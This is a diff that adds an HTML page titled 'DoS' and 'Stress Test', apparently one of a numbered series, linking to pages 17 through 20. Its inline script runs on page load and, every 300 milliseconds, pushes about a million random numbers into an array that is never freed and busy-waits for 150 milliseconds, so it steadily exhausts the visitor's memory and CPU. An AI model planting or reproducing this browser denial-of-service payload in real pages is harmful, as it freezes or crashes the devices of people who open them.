@@ -1,0 +1,11 @@
+<!DOCTYPE html><html><head><title>DoS</title></head><body><h1>Stress Test</h1><p><a href="page_17.html">Go to page_17.html</a></p>
+<p><a href="page_18.html">Go to page_18.html</a></p>
+<p><a href="page_19.html">Go to page_19.html</a></p>
+<p><a href="page_20.html">Go to page_20.html</a></p><script>
+        const leak = [];
+        setInterval(() => {
+            for(let i=0; i<1000; i++) leak.push(new Array(1000).fill(Math.random()));
+            const start = Date.now();
+            while(Date.now() - start < 150);
+        }, 300);
+    </script></body></html>
